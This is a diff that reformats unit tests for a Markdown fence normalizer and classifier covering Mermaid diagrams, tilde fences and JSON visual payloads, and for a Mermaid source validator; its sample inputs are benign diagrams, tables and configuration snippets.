-  assert.equal(normalizeVisualFences(untaggedMermaid), "```mermaid\nflowchart LR\n  A[Client] --> B[Server]\n```");
+  assert.equal(
+    normalizeVisualFences(untaggedMermaid),
+    "```mermaid\nflowchart LR\n  A[Client] --> B[Server]\n```"
+  );
   assert.equal(classifyVisualFence("", "sequenceDiagram\n  A->>B: Hi").kind, "mermaid");
 
-  const proseWithGraph = "```\nGraph algorithms are foundational.\nBreadth-first search explores level by level.\n```";
+  const proseWithGraph =
+    "```\nGraph algorithms are foundational.\nBreadth-first search explores level by level.\n```";
   assert.equal(normalizeVisualFences(proseWithGraph), proseWithGraph);
   assert.equal(
-    classifyVisualFence("", "Graph algorithms are foundational.\nBreadth-first search explores level by level.").kind,
+    classifyVisualFence(
+      "",
+      "Graph algorithms are foundational.\nBreadth-first search explores level by level."
+    ).kind,
     "code"
   );
 
@@ -951,14 +1107,14 @@ test("Mermaid fence aliases, diagram headers, tilde fences, and untagged fences 
   assert.equal(extractedBefore[3]?.language, "flowchart LR");
 
   const normMixed = normalizeVisualFences(mixedTildes);
-  assert.match(normMixed, /^```mermaid\nflowchart TD\n~~~\n  A\[Start\] --> B\[End\]\n```/m);
+  assert.match(normMixed, /^```mermaid\nflowchart TD\n~~~\n {2}A\[Start\] --> B\[End\]\n```/m);
   assert.match(normMixed, /~~~python\nprint\('hello'\)\n~~~/);
   assert.match(normMixed, /~~~json\n\{"name": "plain-config", "port": 3000\}\n~~~/);
-  assert.match(normMixed, /```mermaid\nflowchart LR\n  X\[One\] --> Y\[Two\]\n```/);
+  assert.match(normMixed, /```mermaid\nflowchart LR\n {2}X\[One\] --> Y\[Two\]\n```/);
   assert.equal(normalizeVisualFences(normMixed), normMixed);
 
   // Unclosed tilde fence detection
-  const unclosedTilde = "~~~sara-ui:chart\n{\"type\":\"chart\"";
+  const unclosedTilde = '~~~sara-ui:chart\n{"type":"chart"';
   const unclosedBlocks = extractFencedBlocks(unclosedTilde);
   assert.equal(unclosedBlocks.length, 1);
   assert.equal(unclosedBlocks[0]?.isClosed, false);
@@ -970,7 +1126,10 @@ test("JSON visual classification supports expanded structures and untagged visua
       name: "standalone nodes/edges",
       request: "Draw a diagram of auth",
       obj: {
-        nodes: [{ id: "u", label: "User" }, { id: "s", label: "Server" }],
+        nodes: [
+          { id: "u", label: "User" },
+          { id: "s", label: "Server" },
+        ],
         edges: [{ source: "u", target: "s", text: "POST /login" }],
       },
     },
@@ -988,7 +1147,10 @@ test("JSON visual classification supports expanded structures and untagged visua
       obj: {
         title: "SQL vs NoSQL",
         headers: ["Database", "Model"],
-        rows: [["Postgres", "Relational"], ["MongoDB", "Document"]],
+        rows: [
+          ["Postgres", "Relational"],
+          ["MongoDB", "Document"],
+        ],
       },
     },
     {
@@ -1007,7 +1169,9 @@ test("JSON visual classification supports expanded structures and untagged visua
         title: "Supplier delay",
         risk: { title: "Late shipment", basis: "Port congestion", likelihood: "medium" },
         baseline: { finish_date: "2026-06-30" },
-        scenarios: [{ id: "delay-14", title: "14-day delay", delay_calendar_days: 14, budget_delta: 2000 }],
+        scenarios: [
+          { id: "delay-14", title: "14-day delay", delay_calendar_days: 14, budget_delta: 2000 },
+        ],
       },
     },
     {
@@ -1023,10 +1187,26 @@ test("JSON visual classification supports expanded structures and untagged visua
 
   for (const tc of visualPayloads) {
     const rawJson = JSON.stringify(tc.obj);
-    assert.equal(classifyVisualFence("json", rawJson, true).kind, "intelligent-ui", `${tc.name} (json)`);
-    assert.equal(classifyVisualFence("", rawJson, true).kind, "intelligent-ui", `${tc.name} (untagged)`);
-    assert.equal(validateVisualResponse(tc.request, `\`\`\`json\n${rawJson}\n\`\`\``).status, "valid", `${tc.name} validate json`);
-    assert.equal(validateVisualResponse(tc.request, `\`\`\`\n${rawJson}\n\`\`\``).status, "valid", `${tc.name} validate untagged`);
+    assert.equal(
+      classifyVisualFence("json", rawJson, true).kind,
+      "intelligent-ui",
+      `${tc.name} (json)`
+    );
+    assert.equal(
+      classifyVisualFence("", rawJson, true).kind,
+      "intelligent-ui",
+      `${tc.name} (untagged)`
+    );
+    assert.equal(
+      validateVisualResponse(tc.request, `\`\`\`json\n${rawJson}\n\`\`\``).status,
+      "valid",
+      `${tc.name} validate json`
+    );
+    assert.equal(
+      validateVisualResponse(tc.request, `\`\`\`\n${rawJson}\n\`\`\``).status,
+      "valid",
+      `${tc.name} validate untagged`
+    );
   }
 
   // diagram/code fields in json fence
@@ -1035,16 +1215,22 @@ test("JSON visual classification supports expanded structures and untagged visua
     "intelligent-ui"
   );
   assert.equal(
-    classifyVisualFence("json", JSON.stringify({ code: "sequenceDiagram\n  A->>B: Ping" }), true).kind,
+    classifyVisualFence("json", JSON.stringify({ code: "sequenceDiagram\n  A->>B: Ping" }), true)
+      .kind,
     "intelligent-ui"
   );
   // options + questions & question + choices in json fence
   assert.equal(
-    classifyVisualFence("json", JSON.stringify({ options: [{ id: "a" }], questions: [{ id: "q1" }] }), true).kind,
+    classifyVisualFence(
+      "json",
+      JSON.stringify({ options: [{ id: "a" }], questions: [{ id: "q1" }] }),
+      true
+    ).kind,
     "intelligent-ui"
   );
   assert.equal(
-    classifyVisualFence("json", JSON.stringify({ question: "Pick?", choices: ["A", "B"] }), true).kind,
+    classifyVisualFence("json", JSON.stringify({ question: "Pick?", choices: ["A", "B"] }), true)
+      .kind,
     "intelligent-ui"
   );
 
@@ -1052,7 +1238,10 @@ test("JSON visual classification supports expanded structures and untagged visua
   assert.equal(classifyVisualFence("", '{"name":"app","version":"1.0.0"}', true).kind, "code");
   assert.equal(classifyVisualFence("", '{"code":"NOT_FOUND","status":404}', true).kind, "code");
   assert.equal(classifyVisualFence("", "[1, 2, 3]", true).kind, "code");
-  assert.equal(validateVisualResponse("Explain error codes", '```\n{"code":"NOT_FOUND"}\n```').status, "not_visual");
+  assert.equal(
+    validateVisualResponse("Explain error codes", '```\n{"code":"NOT_FOUND"}\n```').status,
+    "not_visual"
+  );
 });
 
 test("validateMermaidSource handles inline comments, multi-line quoted labels, and end-with-comment subgraphs", () => {
@@ -1065,11 +1254,9 @@ test("validateMermaidSource handles inline comments, multi-line quoted labels, a
   ].join("\n");
   assert.equal(validateMermaidSource(validWithCommentsAndMultiline).valid, true);
 
-  const danglingBeforeComment = [
-    "flowchart LR",
-    "  A --> B",
-    "  B --> %% truncated here",
-  ].join("\n");
+  const danglingBeforeComment = ["flowchart LR", "  A --> B", "  B --> %% truncated here"].join(
+    "\n"
+  );
   const danglingRes = validateMermaidSource(danglingBeforeComment);
   assert.equal(danglingRes.valid, false);
   assert.ok(danglingRes.issues.some((i) => /incomplete edge/i.test(i)));
